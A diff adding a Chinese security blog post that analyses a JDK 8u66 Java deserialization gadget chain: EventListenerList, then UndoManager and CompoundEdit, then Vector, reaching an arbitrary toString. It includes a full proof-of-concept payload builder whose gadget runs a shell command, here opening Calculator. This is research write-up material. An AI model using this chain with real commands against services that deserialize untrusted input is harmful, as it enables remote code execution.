@@ -1,0 +1,273 @@
+{
+  "title": "EventListenerList触发任意toString",
+  "date": "2026-05-27T14:25:36+08:00",
+  "lastmod": "2026-05-29T17:44:10+08:00",
+  "draft": false,
+  "url": "/2026/05/27/eventlistenerlist触发任意tostring/",
+  "wordpress_id": 1390,
+  "wordpress_source": "https://sun1028.top/2026/05/27/eventlistenerlist%e8%a7%a6%e5%8f%91%e4%bb%bb%e6%84%8ftostring/",
+  "description": "JDK原生触发toString的链子 依赖 jdk8u66 链子分析 EventListenerList&nb […]",
+  "categories": [
+    "JAVA"
+  ],
+  "tags": []
+}
+
+<p class="wp-block-paragraph">JDK原生触发toString的链子</p>
+<h1 class="wp-block-heading">依赖</h1>
+<p class="wp-block-paragraph">jdk8u66</p>
+<h1 class="wp-block-heading">链子分析</h1>
+<p class="wp-block-paragraph">EventListenerList 是 Swing 里保存监听器的类，实现了Serializable<br/>链子</p>
+<pre class="wp-block-code"><code>ObjectInputStream.readObject()
+ -&gt; EventListenerList.readObject()
+ -&gt; add(Class.forName(name), listener)
+ -&gt; add 里发现 listener 不是指定 Class 的实例
+ -&gt; 拼异常字符串："Listener " + listener
+ -&gt; listener.toString()
+ -&gt; UndoManager.toString()
+ -&gt; CompoundEdit.toString()
+ -&gt; Vector.toString()
+ -&gt; Vector 里的任意对象.toString()
+</code></pre>
+<p class="wp-block-paragraph">先来看</p>
+<h2 class="wp-block-heading">javax.swing.event.EventListenerList#readObject()</h2>
+<pre class="wp-block-code"><code>    private void readObject(ObjectInputStream s)
+        throws IOException, ClassNotFoundException {
+        listenerList = NULL_ARRAY;
+        s.defaultReadObject();
+        Object listenerTypeOrNull;
+
+        while (null != (listenerTypeOrNull = s.readObject())) {
+            ClassLoader cl = Thread.currentThread().getContextClassLoader();
+            EventListener l = (EventListener)s.readObject();
+            String name = (String) listenerTypeOrNull;
+            ReflectUtil.checkPackageAccess(name);
+            add((Class&lt;EventListener&gt;)Class.forName(name, true, cl), l);
+        }
+    }
+</code></pre>
+<figure class="wp-block-image size-large"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/media/remote/76debe0dba2f704eb7141945.png"><img alt="" class="lazyload lazyload-style-1" data-original="/media/remote/76debe0dba2f704eb7141945.png" decoding="async" loading="lazy" src="/media/remote/76debe0dba2f704eb7141945.png"/></div></figure>
+<p class="wp-block-paragraph">可以看到有一个循环读取的功能，同时这一句<code>EventListener l = (EventListener)s.readObject();</code>返回Object类型，然后会在进行时强制类型转换为<code>java.util.EventListener</code><br/>若我们传入的<code>listener</code>对象没有实现<code>EventListener</code>就不会走到<code>add()</code>而是抛出<code>ClassCastException</code><br/>强硬条件就是：<br/>listener 对象必须能转成 EventListener<br/>listenerTypeOrNull 必须是 String</p>
+<p class="wp-block-paragraph">真正触发toString的是add()中的类型检查，我们跟进到add()看一下</p>
+<pre class="wp-block-code"><code>public synchronized &lt;T extends EventListener&gt; void add(Class&lt;T&gt; t, T l) {  
+    if (l==null) {  
+        // In an ideal world, we would do an assertion here  
+        // to help developers know they are probably doing        // something wrong        return;  
+    }  
+    if (!t.isInstance(l)) {  
+        throw new IllegalArgumentException("Listener " + l +  
+                                     " is not of type " + t);  
+    }  
+    if (listenerList == NULL_ARRAY) {  
+        // if this is the first listener added,  
+        // initialize the lists        listenerList = new Object[] { t, l };  
+    } else {  
+        // Otherwise copy the array and add the new listener  
+        int i = listenerList.length;  
+        Object[] tmp = new Object[i+2];  
+        System.arraycopy(listenerList, 0, tmp, 0, i);  
+  
+        tmp[i] = t;  
+        tmp[i+1] = l;  
+  
+        listenerList = tmp;  
+    }  
+}
+</code></pre>
+<figure class="wp-block-gallery has-nested-images columns-default is-cropped wp-block-gallery-1 is-layout-flex wp-block-gallery-is-layout-flex">
+<figure class="wp-block-image"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/media/remote/e34dd6a908a30d992d116437.png"><img alt="image.png" class="lazyload lazyload-style-1" data-original="/media/remote/e34dd6a908a30d992d116437.png" decoding="async" loading="lazy" src="/media/remote/e34dd6a908a30d992d116437.png"/></div></figure>
+</figure>
+<p class="wp-block-paragraph">其中有这样一个判断</p>
+<pre class="wp-block-code"><code>if (!t.isInstance(l)) {
+    throw new IllegalArgumentException(
+        "Listener " + l + " is not of type " + t
+    );
+}
+</code></pre>
+<p class="wp-block-paragraph">重点在<code>"Listener " + l</code>此处，java在进行字符串拼接时会隐式调用toString<br/>所以我们只要让</p>
+<pre class="wp-block-code"><code>t.isInstance(l) == false
+</code></pre>
+<p class="wp-block-paragraph">就可以进入到异常分支了<br/>接下来我们去寻找符合条件的对象</p>
+<pre class="wp-block-code"><code>能被强转成 EventListener
+能被序列化 Serializable
+内部有toString方法
+</code></pre>
+<p class="wp-block-paragraph">UndoManager（javax.swing.undo）正好满足<br/>实现了 Serializable、EventListener、UndoableEditListener 等接口</p>
+<h2 class="wp-block-heading">UndoManager#toString()</h2>
+<pre class="wp-block-code"><code>public String toString() {  
+    return super.toString() + " limit: " + limit +  
+        " indexOfNextAdd: " + indexOfNextAdd;  
+}
+</code></pre>
+<p class="wp-block-paragraph">这里调用的还不是任意对象，但 UndoManager.toString() 会继续调用父类逻辑，父类 CompoundEdit 里有一个 edits 字段，这个字段是 Vector，我们跟进看一下</p>
+<h2 class="wp-block-heading">CompoundEdit#toString()</h2>
+<pre class="wp-block-code"><code>public String toString()  
+{  
+    return super.toString()  
+        + " inProgress: " + inProgress  
+        + " edits: " + edits;  
+}
+</code></pre>
+<p class="wp-block-paragraph">inProgress是布尔类型的，而edits是Value对象，会自动触发到他的toString方法<br/>可以通过Vector#add()方法将我们的恶意类添加到其中</p>
+<pre class="wp-block-code"><code>public CompoundEdit() {  
+    super();  
+    inProgress = true;  
+    edits = new Vector&lt;UndoableEdit&gt;();  
+}
+</code></pre>
+<pre class="wp-block-code"><code>public synchronized String toString() {  
+    return super.toString();  
+}
+</code></pre>
+<p class="wp-block-paragraph">继续往上层回溯</p>
+<h2 class="wp-block-heading">AbstractCollection#toString()</h2>
+<pre class="wp-block-code"><code>public String toString() {  
+    Iterator&lt;E&gt; it = iterator();  
+    if (! it.hasNext())  
+        return "[]";  
+  
+    StringBuilder sb = new StringBuilder();  
+    sb.append('[');  
+    for (;;) {  
+        E e = it.next();  
+        sb.append(e == this ? "(this Collection)" : e);  
+        if (! it.hasNext())  
+            return sb.append(']').toString();  
+        sb.append(',').append(' ');  
+    }  
+}
+</code></pre>
+<figure class="wp-block-image size-large"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/media/remote/b5c6389764370b2d04f324e6.png"><img alt="" class="lazyload lazyload-style-1" data-original="/media/remote/b5c6389764370b2d04f324e6.png" decoding="async" loading="lazy" src="/media/remote/b5c6389764370b2d04f324e6.png"/></div></figure>
+<p class="wp-block-paragraph"><br/>关键在此处<code>sb.append(e == this ? "(this Collection)" : e);</code>相当于一个迭代器，我们跟进到StringBuilder.append()</p>
+<pre class="wp-block-code"><code>public StringBuilder append(Object obj) {  
+    return append(String.valueOf(obj));  
+}
+</code></pre>
+<p class="wp-block-paragraph">最后</p>
+<pre class="wp-block-code"><code>public static String valueOf(Object obj) {  
+    return (obj == null) ? "null" : obj.toString();  
+}
+</code></pre>
+<p class="wp-block-paragraph">可以看到这里就完成了任意类的toString调用了<br/></p>
+<figure class="wp-block-image size-large"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/media/remote/c0cb5222573f44c572f2ae40.png"><img alt="" class="lazyload lazyload-style-1" data-original="/media/remote/c0cb5222573f44c572f2ae40.png" decoding="async" loading="lazy" src="/media/remote/c0cb5222573f44c572f2ae40.png"/></div></figure>
+<h1 class="wp-block-heading">POC</h1>
+<p class="wp-block-paragraph">构造一个恶意类</p>
+<pre class="wp-block-code"><code>import java.io.IOException;  
+import java.io.Serializable;  
+  
+public class Test implements Serializable {  
+    public String name;  
+    public int age;  
+  
+    public Test(String name, int age) {  
+        this.name = name;  
+        this.age = age;  
+    }  
+    @Override  
+    public String toString(){  
+        Runtime runtime = Runtime.getRuntime();  
+        try {  
+            runtime.exec("open -a Calculator");  
+        } catch (IOException e) {  
+            throw new RuntimeException(e);  
+        }  
+        return "name: " + name + ", age: " + age;  
+    }  
+}
+</code></pre>
+<p class="wp-block-paragraph">触发的POC</p>
+<pre class="wp-block-code"><code>import javax.swing.event.EventListenerList;  
+import javax.swing.undo.CompoundEdit;  
+import javax.swing.undo.UndoManager;  
+import java.io.ByteArrayInputStream;  
+import java.io.ByteArrayOutputStream;  
+import java.io.ObjectInputStream;  
+import java.io.ObjectOutputStream;  
+import java.lang.reflect.Field;  
+import java.util.Base64;  
+import java.util.Vector;  
+  
+public class EventListenerListPoc {  
+    public static void main(String[] args) throws Exception {  
+        Test evil = new Test("sun", 20);  
+        EventListenerList payload = makePayload(evil);  
+  
+        byte[] data = serialize(payload);  
+        System.out.println("[+] payload bytes length: " + data.length);  
+        System.out.println("[+] payload base64:");  
+        System.out.println(Base64.getEncoder().encodeToString(data));  
+        System.out.println("[+] deserialize now, Test.toString() should be triggered");  
+  
+        try {  
+            deserialize(data);  
+        } catch (IllegalArgumentException expected) {  
+            System.out.println("[+] chain reached toString(), then EventListenerList.add threw:");  
+            System.out.println("    " + expected.getClass().getName());  
+        }  
+    }  
+  
+    private static EventListenerList makePayload(Object evil) throws Exception {  
+        UndoManager undoManager = new UndoManager();  
+  
+        Vector&lt;Object&gt; edits = new Vector&lt;Object&gt;();  
+        edits.add(evil);  
+  
+        setField(undoManager, CompoundEdit.class, "edits", edits);  
+  
+        EventListenerList eventListenerList = new EventListenerList();  
+        setField(eventListenerList, EventListenerList.class, "listenerList",  
+                new Object[]{Class.class, undoManager});  
+  
+        return eventListenerList;  
+    }  
+  
+    private static byte[] serialize(Object object) throws Exception {  
+        ByteArrayOutputStream bos = new ByteArrayOutputStream();  
+        ObjectOutputStream oos = new ObjectOutputStream(bos);  
+        oos.writeObject(object);  
+        oos.close();  
+        return bos.toByteArray();  
+    }  
+  
+    private static Object deserialize(byte[] data) throws Exception {  
+        ObjectInputStream ois = new ObjectInputStream(new ByteArrayInputStream(data));  
+        return ois.readObject();  
+    }  
+  
+    private static void setField(Object target, Class&lt;?&gt; ownerClass, String fieldName, Object value)  
+            throws Exception {  
+        Field field = ownerClass.getDeclaredField(fieldName);  
+        field.setAccessible(true);  
+        field.set(target, value);  
+    }  
+}
+</code></pre>
+<figure class="wp-block-image size-large"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/media/remote/7b44a6e0175f343aed39fc48.png"><img alt="" class="lazyload lazyload-style-1" data-original="/media/remote/7b44a6e0175f343aed39fc48.png" decoding="async" loading="lazy" src="/media/remote/7b44a6e0175f343aed39fc48.png"/></div></figure>
+<p class="wp-block-paragraph"><br/>完整调用栈</p>
+<pre class="wp-block-code"><code>toString:19, Test
+valueOf:2994, String (java.lang)
+append:131, StringBuilder (java.lang)
+toString:462, AbstractCollection (java.util)
+toString:1000, Vector (java.util)
+valueOf:2994, String (java.lang)
+append:131, StringBuilder (java.lang)
+toString:258, CompoundEdit (javax.swing.undo)
+toString:621, UndoManager (javax.swing.undo)
+valueOf:2994, String (java.lang)
+append:131, StringBuilder (java.lang)
+add:187, EventListenerList (javax.swing.event)
+readObject:277, EventListenerList (javax.swing.event)
+invoke0:-1, NativeMethodAccessorImpl (sun.reflect)
+invoke:62, NativeMethodAccessorImpl (sun.reflect)
+invoke:43, DelegatingMethodAccessorImpl (sun.reflect)
+invoke:497, Method (java.lang.reflect)
+invokeReadObject:1058, ObjectStreamClass (java.io)
+readSerialData:1900, ObjectInputStream (java.io)
+readOrdinaryObject:1801, ObjectInputStream (java.io)
+readObject0:1351, ObjectInputStream (java.io)
+readObject:371, ObjectInputStream (java.io)
+unserialize:68, POC
+main:15, POC
+</code></pre>
+<p class="wp-block-paragraph"></p>
+
